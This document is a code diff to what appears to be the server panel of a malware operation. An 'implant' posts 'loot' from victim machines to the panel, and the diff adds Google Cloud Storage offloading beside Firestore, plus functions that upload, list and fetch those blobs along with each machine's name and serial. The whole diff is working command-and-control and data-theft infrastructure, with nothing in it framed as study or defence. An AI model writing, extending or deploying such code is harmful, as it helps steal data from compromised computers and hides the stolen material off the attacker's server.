@@ -393,19 +393,29 @@ def _loot_gcm_key() -> bytes:
     return hashlib.sha256(conf().get("KEY", "").encode()).digest()
 
 
-# --- firestore offload --------------------------------------------------------
+# --- firebase offload ---------------------------------------------------------
 #
-# Loot blobs are stored in Firestore instead of on the VPS disk when a service
-# account is configured. Firestore documents cap at 1 MiB, so a blob is split
-# into base64 chunks: one meta doc (serial/build/stamp/name/size/chunks) plus
-# one doc per chunk. The implant is unchanged - it still POSTs to the panel.
+# Loot blobs leave the VPS disk when Firebase is configured:
+#   Storage bucket (preferred): raw objects, no size ceiling.
+#   Firestore (fallback): chunked documents, 1 MiB per doc.
+# The implant is unchanged - it still POSTs to the panel.
 
 FS_COLLECTION = "loot"
 FS_CHUNK = 512 * 1024                  # raw bytes per chunk (~683 KB as base64)
 FS_BASE = os.environ.get("FIREBASE_BASE_URL", "https://firestore.googleapis.com")
+GS_BASE = os.environ.get("FIREBASE_STORAGE_URL", "https://storage.googleapis.com")
 FS_TOKEN_URL = os.environ.get("FIREBASE_TOKEN_URL", "https://oauth2.googleapis.com/token")
 
 _fs_cache = {"token": "", "expires": 0.0}
+
+
+def storage_enabled() -> bool:
+    c = conf()
+    if not c.get("FIREBASE_BUCKET", ""):
+        return False
+    if GS_BASE != "https://storage.googleapis.com":
+        return True   # local test server: no auth
+    return Path(c.get("FIREBASE_SA", "/nonexistent")).is_file()
 
 
 def firebase_enabled() -> bool:
@@ -421,11 +431,11 @@ def _fs_project() -> str:
     return conf().get("FIREBASE_PROJECT", "")
 
 
-def _fs_token() -> str:
+def _fs_token(scope: str = "https://www.googleapis.com/auth/datastore") -> str:
     """Service-account OAuth token (RS256 JWT assertion), cached ~50 min."""
     if _fs_cache["token"] and time.time() < _fs_cache["expires"]:
         return _fs_cache["token"]
-    if FS_BASE != "https://firestore.googleapis.com":
+    if FS_BASE != "https://firestore.googleapis.com" or GS_BASE != "https://storage.googleapis.com":
         return "mock"   # local test server: no auth
     import json as _json
     from cryptography.hazmat.primitives import hashes, serialization
@@ -433,7 +443,7 @@ def _fs_token() -> str:
     sa = _json.loads(Path(conf()["FIREBASE_SA"]).read_text())
     now = int(time.time())
     header = {"alg": "RS256", "typ": "JWT"}
-    claims = {"iss": sa["client_email"], "scope": "https://www.googleapis.com/auth/datastore",
+    claims = {"iss": sa["client_email"], "scope": scope,
               "aud": FS_TOKEN_URL, "iat": now, "exp": now + 3600}
     b64u = lambda b: base64.urlsafe_b64encode(b).rstrip(b"=")
     signing_input = b64u(_json.dumps(header).encode()) + b"." + b64u(_json.dumps(claims).encode())
@@ -444,10 +454,79 @@ def _fs_token() -> str:
         "grant_type": "urn:ietf:params:oauth:grant-type:jwt-bearer",
         "assertion": assertion}).encode()
     req = urllib.request.Request(FS_TOKEN_URL, data=body)
-    resp = json.loads(urllib.request.urlopen(req, timeout=15).read())
+    resp = _json.loads(urllib.request.urlopen(req, timeout=15).read())
     _fs_cache["token"] = resp["access_token"]
     _fs_cache["expires"] = time.time() + 3000
     return _fs_cache["token"]
+
+
+# --- storage bucket -----------------------------------------------------------
+
+def _gs_bucket() -> str:
+    return conf().get("FIREBASE_BUCKET", "")
+
+
+def _gs_object(serial: str, build: str, stamp: str) -> str:
+    return f"loot/{serial}/{build}/{stamp}.loot"
+
+
+def gs_store_blob(serial: str, build: str, stamp: str, name: str, data: bytes) -> bool:
+    """Upload one object with the machine name in its metadata."""
+    try:
+        bucket = _gs_bucket()
+        obj = _gs_object(serial, build, stamp)
+        boundary = "rbh" + base64.b16encode(os.urandom(8)).decode()
+        meta = json.dumps({"name": obj, "metadata": {"machine": name or ""}}).encode()
+        body = (f"--{boundary}\r\nContent-Type: application/json; charset=UTF-8\r\n\r\n".encode() + meta +
+                f"\r\n--{boundary}\r\nContent-Type: application/octet-stream\r\n\r\n".encode() + data +
+                f"\r\n--{boundary}--\r\n".encode())
+        url = (f"{GS_BASE}/upload/storage/v1/b/{urllib.parse.quote(bucket)}/o"
+               f"?uploadType=multipart&name={urllib.parse.quote(obj)}")
+        req = urllib.request.Request(url, data=body, headers={
+            "Authorization": f"Bearer {_fs_token('https://www.googleapis.com/auth/devstorage.read_write')}",
+            "Content-Type": f"multipart/related; boundary={boundary}"}, method="POST")
+        urllib.request.urlopen(req, timeout=60)
+        return True
+    except Exception:
+        return False
+
+
+def gs_fetch_blob(serial: str, build: str, stamp: str) -> bytes | None:
+    try:
+        bucket = _gs_bucket()
+        obj = _gs_object(serial, build, stamp)
+        url = (f"{GS_BASE}/storage/v1/b/{urllib.parse.quote(bucket)}/o/"
+               f"{urllib.parse.quote(obj, safe='')}?alt=media")
+        req = urllib.request.Request(url, headers={
+            "Authorization": f"Bearer {_fs_token('https://www.googleapis.com/auth/devstorage.read_only')}"})
+        return urllib.request.urlopen(req, timeout=30).read()
+    except Exception:
+        return None
+
+
+def gs_list_items() -> list:
+    """All loot objects: (serial, build, stamp, machine, size, updated)."""
+    items = []
+    try:
+        bucket = _gs_bucket()
+        url = f"{GS_BASE}/storage/v1/b/{urllib.parse.quote(bucket)}/o?prefix=loot/"
+        req = urllib.request.Request(url, headers={
+            "Authorization": f"Bearer {_fs_token('https://www.googleapis.com/auth/devstorage.read_only')}"})
+        page = json.loads(urllib.request.urlopen(req, timeout=20).read() or b"{}")
+        for it in page.get("items", []):
+            parts = it.get("name", "").split("/")
+            if len(parts) != 4 or not parts[3].endswith(".loot"):
+                continue
+            items.append({
+                "serial": parts[1], "build": parts[2],
+                "stamp": parts[3][:-len(".loot")],
+                "name": (it.get("metadata") or {}).get("machine", ""),
+                "size": int(it.get("size", "0")),
+                "created": int(it.get("updated_epoch", 0) or 0),
+            })
+    except Exception:
+        pass
+    return items
 
 
 def _fs_request(method: str, doc: str = "", body: dict = None):
@@ -667,11 +746,12 @@ def loot_machines() -> list:
     except OSError:
         pass
 
-    # Firestore-held blobs, grouped exactly like the local ones so the page
-    # renders the same either way.
-    if firebase_enabled():
+    # Remote-held blobs (Storage bucket preferred, Firestore fallback),
+    # grouped exactly like the local ones so the page renders the same.
+    if storage_enabled() or firebase_enabled():
+        remote = gs_list_items() if storage_enabled() else fs_list_metas()
         by_serial = {m["serial"]: m for m in out}
-        for meta in fs_list_metas():
+        for meta in remote:
             serial = meta["serial"] or "?"
             machine = by_serial.get(serial)
             if machine is None:
@@ -716,13 +796,17 @@ def loot_upload(build, serial, stamp):
     except OSError:
         abort(500)
 
-    # Offload: when Firestore is configured, the blob leaves this disk right
+    # Offload: when Firebase is configured, the blob leaves this disk right
     # after it lands. The name is derived here once (we hold the bytes) and
-    # stored in the metadata doc so listings never need to fetch blobs.
-    if firebase_enabled():
+    # stored alongside so listings never need to fetch blobs.
+    if storage_enabled() or firebase_enabled():
         try:
             name = loot_machine_name(serial, build, stamp) or ""
-            if fs_store_blob(serial, build, stamp, name, data):
+            if storage_enabled():
+                stored = gs_store_blob(serial, build, stamp, name, data)
+            else:
+                stored = fs_store_blob(serial, build, stamp, name, data)
+            if stored:
                 for p in (target, target.with_suffix(".name")):
                     try:
                         p.unlink()
@@ -754,6 +838,8 @@ def loot_download(build, serial, stamp):
             blob = path.read_bytes()
     except OSError:
         blob = None
+    if blob is None and storage_enabled():
+        blob = gs_fetch_blob(serial, build, stamp)
     if blob is None and firebase_enabled():
         blob = fs_fetch_blob(serial, build, stamp)
     if blob is None:
